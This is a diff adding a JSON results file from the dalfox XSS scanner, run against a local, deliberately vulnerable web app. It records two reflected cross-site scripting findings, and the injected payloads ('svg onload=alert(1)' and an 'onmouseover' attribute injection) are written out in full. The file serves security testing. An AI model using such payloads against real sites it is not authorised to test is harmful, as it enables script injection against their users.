@@ -1,0 +1,127 @@
+{
+  "findings": [
+    {
+      "confidence": "high",
+      "confidence_reason": "payload reached an executable position in the parsed response",
+      "cwe": "CWE-79",
+      "data": "http://127.0.0.1:19090/VulnerableApp/XSSWithHtmlTagInjection/LEVEL_1?any=%3Csvg%20onload%3Dalert%281%29%20class%3Ddlx47193ce7%3E",
+      "detection_method": "reflection",
+      "evidence": "DOM verification successful for param any (DOM marker)",
+      "filter": {
+        "allowed": [
+          "\"",
+          "$",
+          "'",
+          "(",
+          ")",
+          "+",
+          ",",
+          "-",
+          ".",
+          "/",
+          ":",
+          ";",
+          "<",
+          "=",
+          ">",
+          "[",
+          "\\",
+          "]",
+          "`",
+          "{",
+          "|",
+          "}"
+        ],
+        "blocked": []
+      },
+      "inject_type": "inHTML",
+      "location": "Query",
+      "message_id": 606,
+      "message_str": "Triggered XSS Payload (DOM marker): any=<svg onload=alert(1) class=dlx47193ce7>",
+      "method": "GET",
+      "param": "any",
+      "payload": "<svg onload=alert(1) class=dlx47193ce7>",
+      "severity": "High",
+      "type": "V",
+      "type_description": "Vulnerable - dalfox asserts this input is exploitable; act on it"
+    },
+    {
+      "confidence": "high",
+      "confidence_reason": "payload reached an executable position in the parsed response",
+      "cwe": "CWE-79",
+      "data": "http://127.0.0.1:19090/VulnerableApp/XSSInImgTagAttribute/LEVEL_1?src=x%20onmouseover%3Dalert%281%29%20class%3Ddlx47193ce7%20",
+      "detection_method": "reflection",
+      "evidence": "DOM verification successful for param src (DOM marker)",
+      "filter": {
+        "allowed": [
+          "\"",
+          "$",
+          "'",
+          "(",
+          ")",
+          "+",
+          ",",
+          "-",
+          ".",
+          "/",
+          ":",
+          ";",
+          "<",
+          "=",
+          ">",
+          "[",
+          "\\",
+          "]",
+          "`",
+          "{",
+          "|",
+          "}"
+        ],
+        "blocked": []
+      },
+      "inject_type": "inHTML",
+      "location": "Query",
+      "message_id": 606,
+      "message_str": "Triggered XSS Payload (DOM marker): src=x onmouseover=alert(1) class=dlx47193ce7 ",
+      "method": "GET",
+      "param": "src",
+      "payload": "x onmouseover=alert(1) class=dlx47193ce7 ",
+      "severity": "High",
+      "type": "V",
+      "type_description": "Vulnerable - dalfox asserts this input is exploitable; act on it"
+    }
+  ],
+  "meta": {
+    "dalfox_version": "3.3.0",
+    "dedup_mode": "exact",
+    "failed_requests": 0,
+    "findings_count": 2,
+    "incomplete": false,
+    "scan_duration_ms": 60,
+    "target_summary": [
+      {
+        "findings_count": 1,
+        "method": "GET",
+        "status": "findings",
+        "target": "http://127.0.0.1:19090/VulnerableApp/XSSInImgTagAttribute/LEVEL_1"
+      },
+      {
+        "findings_count": 1,
+        "method": "GET",
+        "status": "findings",
+        "target": "http://127.0.0.1:19090/VulnerableApp/XSSWithHtmlTagInjection/LEVEL_1"
+      },
+      {
+        "findings_count": 0,
+        "method": "GET",
+        "status": "clean",
+        "target": "http://127.0.0.1:19090/VulnerableApp/XSSWithHtmlTagInjection/LEVEL_4"
+      }
+    ],
+    "targets": [
+      "targets.txt"
+    ],
+    "targets_deduplicated": 0,
+    "total_requests": 408
+  }
+}
